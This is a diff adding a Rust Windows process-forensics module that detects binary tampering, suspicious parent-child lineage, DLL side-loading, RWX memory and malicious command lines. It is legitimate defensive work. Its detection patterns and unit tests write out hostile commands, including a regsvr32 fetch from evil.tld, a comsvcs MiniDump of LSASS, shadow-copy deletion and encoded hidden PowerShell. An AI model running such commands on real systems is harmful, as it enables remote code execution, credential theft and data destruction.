@@ -1,0 +1,864 @@
+use std::collections::{HashMap, HashSet};
+use std::ffi::c_void;
+use std::io::Read;
+use std::path::Path;
+use std::sync::{Arc, Mutex};
+use std::time::{Duration, Instant};
+
+use sha2::{Digest, Sha256};
+use windows::Win32::Foundation::{CloseHandle, FILETIME, HANDLE, HMODULE};
+use windows::Win32::System::Diagnostics::ToolHelp::{
+    CreateToolhelp32Snapshot, Process32FirstW, Process32NextW, PROCESSENTRY32W, TH32CS_SNAPPROCESS,
+};
+use windows::Win32::System::Memory::{
+    VirtualQueryEx, MEMORY_BASIC_INFORMATION, MEM_COMMIT, MEM_PRIVATE, PAGE_EXECUTE_READWRITE,
+};
+use windows::Win32::System::ProcessStatus::{K32EnumProcessModulesEx, K32GetModuleFileNameExW};
+use windows::Win32::System::Threading::{
+    GetProcessTimes, OpenProcess, PROCESS_QUERY_INFORMATION, PROCESS_QUERY_LIMITED_INFORMATION,
+    PROCESS_VM_READ,
+};
+
+use crate::db::KnownAppIdentity;
+use crate::trust::{verify_file_signature, SignatureStatus};
+
+const OFFICE_OR_READER_PARENTS: &[&str] = &[
+    "winword.exe",
+    "excel.exe",
+    "powerpnt.exe",
+    "outlook.exe",
+    "acrord32.exe",
+    "acrobat.exe",
+    "foxitreader.exe",
+    "onenote.exe",
+    "mspub.exe",
+];
+
+const SHELL_OR_LOLBIN_CHILDREN: &[&str] = &[
+    "powershell.exe",
+    "pwsh.exe",
+    "cmd.exe",
+    "wscript.exe",
+    "cscript.exe",
+    "mshta.exe",
+    "rundll32.exe",
+    "regsvr32.exe",
+    "certutil.exe",
+    "bitsadmin.exe",
+];
+
+const SERVICE_PARENTS: &[&str] = &["wmiprvse.exe", "services.exe", "svchost.exe", "taskeng.exe"];
+
+const KNOWN_JIT_HOSTS: &[&str] = &[
+    "chrome.exe",
+    "msedge.exe",
+    "firefox.exe",
+    "brave.exe",
+    "opera.exe",
+    "vivaldi.exe",
+    "code.exe",
+    "node.exe",
+    "java.exe",
+    "javaw.exe",
+    "dotnet.exe",
+    "powershell.exe",
+    "pwsh.exe",
+];
+
+#[derive(Debug, Clone, PartialEq, Eq)]
+pub enum MutationCheck {
+    Unchanged,
+    TrustedVendorUpdate,
+    Tampered { old_hash: String, new_hash: String },
+}
+
+/// Stream-hash an executable file on disk with SHA-256 (64 KB chunks).
+pub fn compute_file_sha256(path: &Path) -> Option<String> {
+    let mut file = std::fs::File::open(path).ok()?;
+    let mut hasher = Sha256::new();
+    let mut buf = [0u8; 65_536];
+    loop {
+        let n = file.read(&mut buf).ok()?;
+        if n == 0 {
+            break;
+        }
+        hasher.update(&buf[..n]);
+    }
+    let digest = hasher.finalize();
+    Some(digest.iter().map(|b| format!("{b:02x}")).collect())
+}
+
+/// Binary Mutation Guard: detect when a previously Allowed executable changes its
+/// SHA-256 hash without a matching valid vendor certificate thumbprint.
+pub fn check_binary_mutation(
+    prev: &KnownAppIdentity,
+    current_sha256: &str,
+    current_sig: &SignatureStatus,
+) -> MutationCheck {
+    if prev.decision != "allow" {
+        return MutationCheck::Unchanged;
+    }
+    let Some(ref old_hash) = prev.sha256 else {
+        return MutationCheck::Unchanged;
+    };
+    if old_hash.eq_ignore_ascii_case(current_sha256) {
+        return MutationCheck::Unchanged;
+    }
+
+    // Legitimate vendor auto-update: both old and new binaries share the same valid cert thumbprint.
+    if let (
+        Some(prev_tp),
+        SignatureStatus::Signed {
+            thumbprint: Some(curr_tp),
+            ..
+        },
+    ) = (prev.signer_thumbprint.as_deref(), current_sig)
+    {
+        if prev_tp.eq_ignore_ascii_case(curr_tp) {
+            return MutationCheck::TrustedVendorUpdate;
+        }
+    }
+
+    MutationCheck::Tampered {
+        old_hash: old_hash.clone(),
+        new_hash: current_sha256.to_string(),
+    }
+}
+
+/// Snapshot of Windows parent-child process relationships via `CreateToolhelp32Snapshot`.
+pub struct ProcessLineageTable {
+    entries: HashMap<u32, (String, u32)>,
+    last_refresh: Instant,
+}
+
+impl ProcessLineageTable {
+    pub fn new() -> Self {
+        let mut t = Self {
+            entries: HashMap::new(),
+            last_refresh: Instant::now() - Duration::from_secs(60),
+        };
+        t.refresh();
+        t
+    }
+
+    pub fn refresh_if_stale(&mut self) {
+        if self.last_refresh.elapsed() >= Duration::from_secs(2) {
+            self.refresh();
+        }
+    }
+
+    pub fn refresh(&mut self) {
+        self.last_refresh = Instant::now();
+        unsafe {
+            let Ok(snap) = CreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0) else {
+                return;
+            };
+            let mut pe = PROCESSENTRY32W {
+                dwSize: std::mem::size_of::<PROCESSENTRY32W>() as u32,
+                ..Default::default()
+            };
+            let mut map = HashMap::with_capacity(256);
+            if Process32FirstW(snap, &mut pe).is_ok() {
+                loop {
+                    let end = pe
+                        .szExeFile
+                        .iter()
+                        .position(|&c| c == 0)
+                        .unwrap_or(pe.szExeFile.len());
+                    let name = String::from_utf16_lossy(&pe.szExeFile[..end]);
+                    map.insert(pe.th32ProcessID, (name, pe.th32ParentProcessID));
+                    if Process32NextW(snap, &mut pe).is_err() {
+                        break;
+                    }
+                }
+            }
+            let _ = CloseHandle(snap);
+            self.entries = map;
+        }
+    }
+
+    pub fn parent_name_of(&self, pid: u32) -> Option<String> {
+        let &(_, ppid) = self.entries.get(&pid)?;
+        self.entries.get(&ppid).map(|(name, _)| name.clone())
+    }
+}
+
+impl Default for ProcessLineageTable {
+    fn default() -> Self {
+        Self::new()
+    }
+}
+
+/// Flag suspicious parent-child process lineage chains associated with phishing macros,
+/// living-off-the-land execution, and service abuse.
+pub fn detect_suspicious_lineage(
+    app_name: &str,
+    app_path: &str,
+    parent_name: Option<&str>,
+    has_external_net: bool,
+) -> Option<String> {
+    let parent = parent_name?.to_lowercase();
+    let child = app_name.to_lowercase();
+    let path_lower = app_path.to_lowercase();
+
+    if OFFICE_OR_READER_PARENTS.iter().any(|&p| p == parent) {
+        if SHELL_OR_LOLBIN_CHILDREN.iter().any(|&c| c == child) {
+            return Some(format!(
+                "Document/Office app ({parent}) spawned script/shell ({child})"
+            ));
+        }
+        if has_external_net
+            && !matches!(
+                child.as_str(),
+                "chrome.exe" | "msedge.exe" | "firefox.exe" | "brave.exe" | "teams.exe"
+            )
+        {
+            return Some(format!(
+                "Document/Office app ({parent}) spawned unexpected network child ({child})"
+            ));
+        }
+    }
+
+    if has_external_net
+        && SERVICE_PARENTS.iter().any(|&p| p == parent)
+        && (path_lower.contains(r"\users\")
+            || path_lower.contains(r"\temp\")
+            || path_lower.contains(r"\public\"))
+    {
+        return Some(format!(
+            "System service ({parent}) spawned user-writable network binary ({child})"
+        ));
+    }
+
+    None
+}
+
+#[derive(Debug, Clone, Default)]
+pub struct DeepScanResult {
+    pub sha256: Option<String>,
+    pub dll_sideload: Option<String>,
+    pub unbacked_rwx: Option<String>,
+    pub suspicious_cmdline: Option<String>,
+}
+
+struct ScanJob {
+    pid: u32,
+    app_path: String,
+    app_name: String,
+    is_signed: bool,
+}
+
+/// Non-blocking background worker performing SHA-256 hashing, DLL Side-Loading
+/// inspection (`K32EnumProcessModulesEx`), and unbacked `RWX` memory scanning (`VirtualQueryEx`).
+pub struct DeepProcessScanner {
+    results: Arc<Mutex<HashMap<u32, DeepScanResult>>>,
+    inflight: Arc<Mutex<HashSet<u32>>>,
+    tx: std::sync::mpsc::SyncSender<ScanJob>,
+}
+
+impl DeepProcessScanner {
+    pub fn new() -> Self {
+        let results = Arc::new(Mutex::new(HashMap::new()));
+        let inflight = Arc::new(Mutex::new(HashSet::new()));
+        let (tx, rx) = std::sync::mpsc::sync_channel::<ScanJob>(256);
+
+        let res_bg = Arc::clone(&results);
+        let inf_bg = Arc::clone(&inflight);
+        let _ = std::thread::Builder::new()
+            .name("tete-forensics-worker".into())
+            .spawn(move || {
+                let mut hash_cache: HashMap<String, String> = HashMap::new();
+                while let Ok(job) = rx.recv() {
+                    let path_key = job.app_path.to_lowercase();
+                    let sha256 = if let Some(cached) = hash_cache.get(&path_key) {
+                        Some(cached.clone())
+                    } else if let Some(computed) = compute_file_sha256(Path::new(&job.app_path)) {
+                        if hash_cache.len() > 1024 {
+                            hash_cache.clear();
+                        }
+                        hash_cache.insert(path_key, computed.clone());
+                        Some(computed)
+                    } else {
+                        None
+                    };
+
+                    let dll_sideload =
+                        scan_process_dll_sideloading(job.pid, &job.app_path, job.is_signed);
+                    let unbacked_rwx =
+                        scan_process_unbacked_rwx(job.pid, &job.app_name, job.is_signed);
+                    let suspicious_cmdline = query_process_command_line(job.pid)
+                        .and_then(|cmd| analyze_command_line(&job.app_name, &cmd));
+
+                    if let Ok(mut map) = res_bg.lock() {
+                        if map.len() > 1024 {
+                            map.clear();
+                        }
+                        map.insert(
+                            job.pid,
+                            DeepScanResult {
+                                sha256,
+                                dll_sideload,
+                                unbacked_rwx,
+                                suspicious_cmdline,
+                            },
+                        );
+                    }
+                    if let Ok(mut inf) = inf_bg.lock() {
+                        inf.remove(&job.pid);
+                    }
+                }
+            });
+
+        Self {
+            results,
+            inflight,
+            tx,
+        }
+    }
+
+    pub fn lookup_or_schedule(
+        &self,
+        pid: u32,
+        app_path: &str,
+        app_name: &str,
+        is_signed: bool,
+    ) -> Option<DeepScanResult> {
+        if pid <= 4 || app_path.starts_with("PID:") {
+            return None;
+        }
+        if let Ok(map) = self.results.lock() {
+            if let Some(found) = map.get(&pid) {
+                return Some(found.clone());
+            }
+        }
+        if let Ok(mut inf) = self.inflight.lock() {
+            if inf.insert(pid)
+                && self
+                    .tx
+                    .try_send(ScanJob {
+                        pid,
+                        app_path: app_path.to_string(),
+                        app_name: app_name.to_string(),
+                        is_signed,
+                    })
+                    .is_err()
+            {
+                inf.remove(&pid);
+            }
+        }
+        None
+    }
+}
+
+impl Default for DeepProcessScanner {
+    fn default() -> Self {
+        Self::new()
+    }
+}
+
+/// Detect DLL Side-Loading: signed `.exe` loading an unsigned/invalid `.dll` from a user-writable folder.
+pub fn scan_process_dll_sideloading(
+    pid: u32,
+    main_exe_path: &str,
+    main_is_signed: bool,
+) -> Option<String> {
+    if !main_is_signed || pid <= 4 {
+        return None;
+    }
+    unsafe {
+        let Ok(handle) = OpenProcess(PROCESS_QUERY_INFORMATION | PROCESS_VM_READ, false, pid)
+        else {
+            return None;
+        };
+        let mut modules = [HMODULE::default(); 256];
+        let mut needed: u32 = 0;
+        let ok = K32EnumProcessModulesEx(
+            handle,
+            modules.as_mut_ptr(),
+            std::mem::size_of_val(&modules) as u32,
+            &mut needed,
+            0x03, // LIST_MODULES_ALL
+        );
+        let mut finding = None;
+        if ok.as_bool() {
+            let count = (needed as usize / std::mem::size_of::<HMODULE>()).min(modules.len());
+            let mut path_buf = [0u16; 512];
+            for &hmod in &modules[..count] {
+                let len = K32GetModuleFileNameExW(Some(handle), Some(hmod), &mut path_buf);
+                if len == 0 {
+                    continue;
+                }
+                let mod_path = String::from_utf16_lossy(&path_buf[..len as usize]);
+                if mod_path.eq_ignore_ascii_case(main_exe_path) {
+                    continue;
+                }
+                let lower = mod_path.to_lowercase();
+                if !lower.ends_with(".dll") || lower.starts_with(r"c:\windows\") {
+                    continue;
+                }
+                let in_writable = lower.contains(r"\users\")
+                    || lower.contains(r"\temp\")
+                    || lower.contains(r"\downloads\")
+                    || lower.contains(r"\programdata\");
+                if in_writable {
+                    let sig = verify_file_signature(Path::new(&mod_path));
+                    if matches!(
+                        sig,
+                        SignatureStatus::Unsigned | SignatureStatus::Invalid { .. }
+                    ) {
+                        let dll_name = Path::new(&mod_path)
+                            .file_name()
+                            .and_then(|n| n.to_str())
+                            .unwrap_or(&mod_path);
+                        finding = Some(format!(
+                            "Signed executable loaded unsigned/invalid DLL from writable path: {dll_name}"
+                        ));
+                        break;
+                    }
+                }
+            }
+        }
+        let _ = CloseHandle(handle);
+        finding
+    }
+}
+
+/// Scan a non-JIT process's virtual address space for private unbacked `PAGE_EXECUTE_READWRITE` regions
+/// (strong indicator of Process Hollowing or in-memory shellcode injection).
+pub fn scan_process_unbacked_rwx(
+    pid: u32,
+    app_name: &str,
+    is_trusted_signed: bool,
+) -> Option<String> {
+    if pid <= 4 {
+        return None;
+    }
+    let name_lower = app_name.to_lowercase();
+    if is_trusted_signed && KNOWN_JIT_HOSTS.iter().any(|&j| j == name_lower) {
+        return None;
+    }
+    unsafe {
+        let Ok(handle) = OpenProcess(PROCESS_QUERY_INFORMATION, false, pid) else {
+            return None;
+        };
+        let mut addr: usize = 0;
+        let mut mbi = MEMORY_BASIC_INFORMATION::default();
+        let mbi_size = std::mem::size_of::<MEMORY_BASIC_INFORMATION>();
+        let mut finding = None;
+
+        for _ in 0..4096 {
+            let ret = VirtualQueryEx(handle, Some(addr as *const c_void), &mut mbi, mbi_size);
+            if ret == 0 || mbi.RegionSize == 0 {
+                break;
+            }
+            if mbi.State == MEM_COMMIT
+                && mbi.Type == MEM_PRIVATE
+                && mbi.Protect == PAGE_EXECUTE_READWRITE
+                && mbi.RegionSize >= 4096
+            {
+                finding = Some(format!(
+                    "Unbacked private RWX memory region ({} KB at 0x{:X})",
+                    mbi.RegionSize / 1024,
+                    mbi.BaseAddress as usize
+                ));
+                break;
+            }
+            match addr.checked_add(mbi.RegionSize) {
+                Some(next) if next > addr => addr = next,
+                _ => break,
+            }
+        }
+        let _ = CloseHandle(handle);
+        finding
+    }
+}
+
+#[repr(C)]
+struct UnicodeString {
+    length: u16,
+    maximum_length: u16,
+    buffer: *const u16,
+}
+
+#[link(name = "ntdll")]
+extern "system" {
+    fn NtQueryInformationProcess(
+        process_handle: HANDLE,
+        process_information_class: u32,
+        process_information: *mut c_void,
+        process_information_length: u32,
+        return_length: *mut u32,
+    ) -> i32;
+}
+
+/// Query a process's command line via `NtQueryInformationProcess(ProcessCommandLineInformation = 60)`
+/// using only `PROCESS_QUERY_LIMITED_INFORMATION` (100% User-Mode, no WMI, no PEB walking).
+pub fn query_process_command_line(pid: u32) -> Option<String> {
+    const PROCESS_COMMAND_LINE_INFORMATION: u32 = 60;
+    const STATUS_INFO_LENGTH_MISMATCH: i32 = 0xC000_0004u32 as i32;
+    if pid <= 4 {
+        return None;
+    }
+    unsafe {
+        let handle = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, false, pid).ok()?;
+        let mut buf: Vec<u64> = vec![0u64; 512]; // 4096 bytes, 8-byte aligned
+        let mut ret_len: u32 = 0;
+        let mut status = NtQueryInformationProcess(
+            handle,
+            PROCESS_COMMAND_LINE_INFORMATION,
+            buf.as_mut_ptr() as *mut c_void,
+            (buf.len() * 8) as u32,
+            &mut ret_len,
+        );
+        if status == STATUS_INFO_LENGTH_MISMATCH && ret_len > 0 && ret_len <= 65_536 {
+            let needed_u64 = (ret_len as usize).div_ceil(8);
+            buf.resize(needed_u64, 0u64);
+            status = NtQueryInformationProcess(
+                handle,
+                PROCESS_COMMAND_LINE_INFORMATION,
+                buf.as_mut_ptr() as *mut c_void,
+                (buf.len() * 8) as u32,
+                &mut ret_len,
+            );
+        }
+        let _ = CloseHandle(handle);
+
+        if status < 0 || buf.len() * 8 < std::mem::size_of::<UnicodeString>() {
+            return None;
+        }
+
+        let ustr = &*(buf.as_ptr() as *const UnicodeString);
+        if ustr.buffer.is_null() || ustr.length == 0 {
+            return None;
+        }
+        let buf_start = buf.as_ptr() as usize;
+        let buf_end = buf_start + buf.len() * 8;
+        let str_start = ustr.buffer as usize;
+        let str_len_bytes = ustr.length as usize;
+        if str_start < buf_start
+            || !str_start.is_multiple_of(2)
+            || str_start
+                .checked_add(str_len_bytes)
+                .is_none_or(|e| e > buf_end)
+        {
+            return None;
+        }
+        let wide = std::slice::from_raw_parts(ustr.buffer, str_len_bytes / 2);
+        let text = String::from_utf16_lossy(wide).trim().to_string();
+        if text.is_empty() {
+            None
+        } else {
+            Some(text)
+        }
+    }
+}
+
+fn compact_snippet(cmdline: &str) -> String {
+    let collapsed: String = cmdline.split_whitespace().collect::<Vec<_>>().join(" ");
+    if collapsed.chars().count() > 96 {
+        let mut s: String = collapsed.chars().take(93).collect();
+        s.push_str("...");
+        s
+    } else {
+        collapsed
+    }
+}
+
+/// Inspect a process command line for fileless download cradles, Base64/hidden shells,
+/// obfuscation escapes, ransomware shadow-copy deletion, firewall tampering, and LSASS dumping.
+pub fn analyze_command_line(app_name: &str, cmdline: &str) -> Option<String> {
+    let lower = cmdline.to_lowercase();
+    let app = app_name.to_lowercase();
+    let snip = compact_snippet(cmdline);
+
+    // 1. Ransomware shadow-copy / recovery destruction
+    if (lower.contains("vssadmin") && lower.contains("delete") && lower.contains("shadow"))
+        || (lower.contains("shadowcopy") && lower.contains("delete"))
+        || (lower.contains("bcdedit")
+            && (lower.contains("recoveryenabled") || lower.contains("bootstatuspolicy"))
+            && (lower.contains(" no") || lower.contains("ignoreallfailures")))
+        || (lower.contains("wbadmin")
+            && lower.contains("delete")
+            && (lower.contains("catalog") || lower.contains("systemstatebackup")))
+    {
+        return Some(format!(
+            "Ransomware pre-encryption command (shadow copy / recovery deletion): {snip}"
+        ));
+    }
+
+    // 2. Firewall / Defender defense tampering
+    if (lower.contains("netsh")
+        && (lower.contains("advfirewall") || lower.contains("firewall"))
+        && (lower.contains(" off") || lower.contains("disable")))
+        || lower.contains("disablerealtimemonitoring")
+    {
+        return Some(format!(
+            "Defense-evasion command attempting to disable Firewall/Defender: {snip}"
+        ));
+    }
+
+    // 3. Credential dumping (LSASS / SAM / NTDS)
+    if (lower.contains("comsvcs.dll") && lower.contains("minidump"))
+        || (lower.contains("procdump") && lower.contains("lsass"))
+        || (lower.contains("reg")
+            && lower.contains("save")
+            && (lower.contains(r"hklm\sam")
+                || lower.contains(r"hklm\security")
+                || lower.contains(r"hklm\system")))
+        || (lower.contains("ntdsutil") && lower.contains("ifm"))
+    {
+        return Some(format!(
+            "Credential-dumping command targeting LSASS/SAM/NTDS: {snip}"
+        ));
+    }
+
+    // 4. Encoded / hidden PowerShell payload
+    let is_ps = app.contains("powershell")
+        || app.contains("pwsh")
+        || lower.contains("powershell")
+        || lower.contains("pwsh");
+    if is_ps {
+        let has_encoded = lower.contains(" -enc ")
+            || lower.contains(" -encodedcommand ")
+            || lower.contains(" -ec ")
+            || lower.contains("frombase64string");
+        let has_hidden = lower.contains("-w hidden")
+            || lower.contains("-windowstyle hidden")
+            || lower.contains("-win hidden");
+        if has_encoded {
+            return Some(format!(
+                "Encoded PowerShell payload execution detected: {snip}"
+            ));
+        }
+        if has_hidden
+            && (lower.contains("http://")
+                || lower.contains("https://")
+                || lower.contains("iex")
+                || lower.contains("invoke-expression")
+                || lower.contains("downloadstring")
+                || lower.contains("bypass"))
+        {
+            return Some(format!(
+                "Hidden-window PowerShell script/network execution: {snip}"
+            ));
+        }
+    }
+
+    // 5. Fileless download cradles & LOLBin proxy execution (Squiblydoo, mshta, certutil, bitsadmin)
+    if ((lower.contains("downloadstring")
+        || lower.contains("downloaddata")
+        || lower.contains("net.webclient"))
+        && (lower.contains("http://") || lower.contains("https://") || lower.contains("iex")))
+        || ((lower.contains("iex(") || lower.contains("invoke-expression"))
+            && (lower.contains("http://") || lower.contains("https://")))
+        || (lower.contains("certutil")
+            && (lower.contains("-urlcache")
+                || lower.contains("-verifyctl")
+                || lower.contains("-decode")))
+        || (lower.contains("regsvr32")
+            && (lower.contains("scrobj.dll") || lower.contains("/i:http")))
+        || (lower.contains("mshta")
+            && (lower.contains("http://")
+                || lower.contains("https://")
+                || lower.contains("vbscript:")
+                || lower.contains("javascript:")))
+        || (lower.contains("rundll32")
+            && (lower.contains("javascript:") || lower.contains("mshtml,runhtmlapplication")))
+        || (lower.contains("bitsadmin")
+            && (lower.contains("/transfer") || lower.contains("/addfile"))
+            && lower.contains("http"))
+    {
+        return Some(format!(
+            "Fileless download cradle / LOLBin proxy command: {snip}"
+        ));
+    }
+
+    // 6. Heavy command obfuscation density (carets `^`, backticks `` ` ``, or `[char]` assembly)
+    let caret_count = cmdline.bytes().filter(|&b| b == b'^').count();
+    let backtick_count = cmdline.bytes().filter(|&b| b == b'`').count();
+    let char_cast_count = lower.matches("[char]").count();
+    if caret_count >= 6 || backtick_count >= 6 || char_cast_count >= 3 {
+        return Some(format!(
+            "Heavily obfuscated command line (^={caret_count}, `={backtick_count}, [char]={char_cast_count}): {snip}"
+        ));
+    }
+
+    None
+}
+
+fn filetime_to_u64(ft: FILETIME) -> u64 {
+    ((ft.dwHighDateTime as u64) << 32) | (ft.dwLowDateTime as u64)
+}
+
+/// Lightweight per-PID CPU utilization tracker using `GetProcessTimes` (`100ns` ticks).
+/// Used by the cross-domain cryptojacking detector to correlate sustained CPU burn with micro-flows.
+#[derive(Default)]
+pub struct ProcessCpuTracker {
+    prev: HashMap<u32, (u64, Instant, u8)>,
+}
+
+impl ProcessCpuTracker {
+    /// Sample single-core-equivalent CPU% (`100.0` = 1 saturated logical core) and
+    /// consecutive high-CPU streak count (`>= 65%`).
+    pub fn sample_cpu(&mut self, pid: u32) -> (f32, u8) {
+        if pid <= 4 {
+            return (0.0, 0);
+        }
+        let Some(total_100ns) = query_process_cpu_100ns(pid) else {
+            return (0.0, 0);
+        };
+        let now = Instant::now();
+        if self.prev.len() > 2048 {
+            self.prev.clear();
+        }
+        match self.prev.get_mut(&pid) {
+            Some((prev_ticks, prev_ts, streak)) => {
+                let elapsed_secs = now.duration_since(*prev_ts).as_secs_f64();
+                if elapsed_secs < 0.15 {
+                    return (0.0, *streak);
+                }
+                let delta_100ns = total_100ns.saturating_sub(*prev_ticks);
+                let cpu_secs = delta_100ns as f64 / 10_000_000.0;
+                let cpu_pct = ((cpu_secs / elapsed_secs) * 100.0) as f32;
+                *prev_ticks = total_100ns;
+                *prev_ts = now;
+                if cpu_pct >= 65.0 {
+                    *streak = streak.saturating_add(1);
+                } else if cpu_pct < 45.0 {
+                    *streak = 0;
+                }
+                (cpu_pct, *streak)
+            }
+            None => {
+                self.prev.insert(pid, (total_100ns, now, 0));
+                (0.0, 0)
+            }
+        }
+    }
+}
+
+fn query_process_cpu_100ns(pid: u32) -> Option<u64> {
+    unsafe {
+        let handle = OpenProcess(PROCESS_QUERY_LIMITED_INFORMATION, false, pid).ok()?;
+        let mut creation = FILETIME::default();
+        let mut exit = FILETIME::default();
+        let mut kernel = FILETIME::default();
+        let mut user = FILETIME::default();
+        let ok = GetProcessTimes(handle, &mut creation, &mut exit, &mut kernel, &mut user).is_ok();
+        let _ = CloseHandle(handle);
+        if ok {
+            Some(filetime_to_u64(kernel).saturating_add(filetime_to_u64(user)))
+        } else {
+            None
+        }
+    }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    #[test]
+    fn sha256_and_binary_mutation_guard() {
+        let exe = std::env::current_exe().unwrap();
+        let h1 = compute_file_sha256(&exe).expect("hash");
+        assert_eq!(h1.len(), 64);
+
+        let identity = KnownAppIdentity {
+            decision: "allow".into(),
+            sha256: Some("aaaa".into()),
+            signer_thumbprint: Some("thumb_vendor_a".into()),
+        };
+
+        // 1. Same hash -> Unchanged
+        assert_eq!(
+            check_binary_mutation(&identity, "aaaa", &SignatureStatus::Unsigned),
+            MutationCheck::Unchanged
+        );
+
+        // 2. Different hash + matching vendor cert thumbprint -> TrustedVendorUpdate
+        assert_eq!(
+            check_binary_mutation(
+                &identity,
+                "bbbb",
+                &SignatureStatus::Signed {
+                    publisher: "Vendor A".into(),
+                    is_microsoft: false,
+                    thumbprint: Some("thumb_vendor_a".into()),
+                }
+            ),
+            MutationCheck::TrustedVendorUpdate
+        );
+
+        // 3. Different hash + unsigned -> Tampered!
+        assert!(matches!(
+            check_binary_mutation(&identity, "cccc", &SignatureStatus::Unsigned),
+            MutationCheck::Tampered { .. }
+        ));
+    }
+
+    #[test]
+    fn process_lineage_live_and_suspicious_chains() {
+        let lineage = ProcessLineageTable::new();
+        let my_pid = std::process::id();
+        assert!(
+            lineage.parent_name_of(my_pid).is_some(),
+            "Expected live Windows ToolHelp snapshot to resolve current test parent"
+        );
+
+        assert!(detect_suspicious_lineage(
+            "powershell.exe",
+            r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe",
+            Some("WINWORD.EXE"),
+            true
+        )
+        .is_some());
+
+        assert!(detect_suspicious_lineage(
+            "chrome.exe",
+            r"C:\Program Files\Google\Chrome\Application\chrome.exe",
+            Some("explorer.exe"),
+            true
+        )
+        .is_none());
+    }
+
+    #[test]
+    fn live_cmdline_cpu_and_malicious_cmdline_scoring() {
+        // Live Windows NtQueryInformationProcess(ProcessCommandLineInformation = 60)
+        let my_pid = std::process::id();
+        let cmd = query_process_command_line(my_pid).expect("current test command line");
+        assert!(!cmd.is_empty());
+
+        let mut cpu = ProcessCpuTracker::default();
+        let _ = cpu.sample_cpu(my_pid);
+
+        // Malicious patterns
+        assert!(analyze_command_line(
+            "powershell.exe",
+            "powershell.exe -nop -w hidden -enc SQBFAFgA"
+        )
+        .is_some());
+        assert!(
+            analyze_command_line("vssadmin.exe", "vssadmin.exe delete shadows /all /quiet")
+                .is_some()
+        );
+        assert!(analyze_command_line(
+            "regsvr32.exe",
+            "regsvr32 /s /n /u /i:http://evil.tld/a.sct scrobj.dll"
+        )
+        .is_some());
+        assert!(analyze_command_line(
+            "rundll32.exe",
+            r"rundll32.exe C:\Windows\System32\comsvcs.dll, MiniDump 624 dump.bin full"
+        )
+        .is_some());
+        assert!(analyze_command_line("cmd.exe", "c^m^d /c p^o^w^e^r^s^h^e^l^l").is_some());
+
+        // Benign developer commands must not trigger
+        assert!(
+            analyze_command_line("cargo.exe", "cargo test --workspace -- --nocapture").is_none()
+        );
+        assert!(analyze_command_line("powershell.exe", "powershell.exe -File build.ps1").is_none());
+    }
+}
